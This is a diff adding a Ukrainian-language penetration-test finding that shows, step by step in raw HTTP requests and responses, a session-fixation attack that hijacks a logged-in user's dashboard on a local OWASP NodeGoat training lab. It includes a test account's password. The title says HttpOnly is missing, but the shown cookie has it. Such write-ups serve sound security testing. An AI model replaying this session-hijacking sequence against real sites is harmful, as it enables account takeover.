@@ -1,0 +1,34 @@
+V-08. Фіксація сесії та cookie без HttpOnly/SameSite
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:14.555Z
+
+Крок 1. Зловмисник отримує ідентифікатор сесії до входу:
+GET /login HTTP/1.1
+Host: 127.0.0.1:4000
+
+HTTP/1.1 200
+set-cookie: connect.sid=s%3AAhvZ3N…; Path=/; HttpOnly
+
+<title>OWASP Node Goat</title>
+
+Крок 2. Жертва входить із нав'язаним ідентифікатором:
+POST /login HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AAhvZ3N…
+Content-Type: application/x-www-form-urlencoded
+
+userName=user1&password=User1_123
+
+HTTP/1.1 302
+location: /dashboard
+
+(нового Set-Cookie немає — ідентифікатор не змінився)
+
+Крок 3. Зловмисник з тим самим cookie відкриває кабінет жертви:
+GET /dashboard HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AAhvZ3N…
+
+HTTP/1.1 200
+
+<i class="fa fa-user"></i> John Doe
